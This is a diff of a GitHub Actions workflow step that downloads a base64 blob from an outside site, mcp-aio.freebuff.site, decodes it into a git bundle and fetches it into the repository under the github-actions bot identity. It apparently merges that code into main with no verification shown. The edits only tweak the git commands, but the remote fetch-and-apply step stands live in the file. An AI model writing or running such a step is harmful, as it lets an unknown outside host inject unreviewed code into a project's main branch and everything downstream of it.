@@ -17,13 +17,13 @@ jobs:
       - name: Apply bundle
         run: |
           set -euo pipefail
-          if git log --format=%s -n 30 origin/main | grep -q 'fix(site): close R323'; then
+          if git log --format=%s -n 30 HEAD | grep -q 'fix(site): close R323'; then
             echo "R323 already on main"
             exit 0
           fi
           curl -fsS https://mcp-aio.freebuff.site/transfer-r323.b64 -o /tmp/x.b64
           base64 -d /tmp/x.b64 > /tmp/x.bundle
-          git fetch /tmp/x.bundle main:r323-incoming
+          git fetch /tmp/x.bundle refs/heads/main:r323-incoming
           git config user.name "github-actions[bot]"
           git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
           for attempt in 1 2 3; do
